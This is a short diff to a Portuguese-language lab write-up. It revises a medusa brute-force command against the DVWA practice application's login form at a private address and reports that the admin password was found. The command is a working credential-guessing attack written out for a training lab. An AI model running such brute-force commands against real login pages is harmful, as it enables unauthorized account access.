@@ -69,10 +69,9 @@ Com o DVWA em nível de segurança **Low** e o cookie `PHPSESSID` capturado pelo
 
 ```bash
 medusa -h 192.168.0.15 -u admin -P wordlists/passwords.txt -M web-form \
-  -m FORM:"dvwa/vulnerabilities/brute/?username=^USER^&password=^PASS^&Login=Login" \
-  -m DENY-SIGNAL:"Username and/or password incorrect." \
-  -m FORM-DATA:"get" \
-  -m COOKIE:"PHPSESSID=SEU_COOKIE_AQUI; security=low"
+  -m PAGE:'/dvwa/login.php' \
+  -m FORM:'username=^USER^&password=^PASS^&Login=Login' \
+  -m 'FAIL=Login failed' -t 6
 ```
 
 * **Resultado:** Senha `password` encontrada para o usuário `admin`.
